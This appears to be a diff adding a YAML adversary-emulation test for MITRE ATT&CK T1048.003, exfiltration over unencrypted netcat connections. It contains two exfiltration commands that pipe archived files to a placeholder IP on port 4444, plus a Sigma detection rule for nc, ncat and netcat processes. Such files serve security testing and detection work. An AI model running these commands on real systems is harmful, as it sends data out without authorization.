@@ -1,0 +1,41 @@
+id: "T1048.003_nc"
+name: "Linux Netcat Data Transfer"
+tactic: "exfiltration"
+platform: "linux"
+description: "Transfer data using netcat (nc) connections"
+mitre_attack:
+  tactic: "Exfiltration"
+  tactic_id: "TA0010"
+  technique: "Exfiltration Over Alternative Protocol"
+  subtechnique: "Exfiltration Over Unencrypted Non-C2 Protocol"
+atomic_tests:
+  - name: "Netcat File Transfer"
+    command: "cat /tmp/collected_data.tar.gz | nc 198.51.100.10 4444"
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "linux"
+  - name: "Netcat Reverse Transfer"
+    command: "nc -w 5 198.51.100.10 4444 < /tmp/exfil.zip"
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "linux"
+detection:
+  sigma_rule: |
+    title: Netcat Data Exfiltration
+    logsource:
+      category: process_creation
+      product: linux
+    detection:
+      selection:
+        Image|endswith:
+          - '/nc'
+          - '/ncat'
+          - '/netcat'
+      condition: selection
+  expected_logs:
+    - source: "auditd"
+      event_id: null
+      description: "Netcat process creation with outbound connection"
+risk_level: "High"
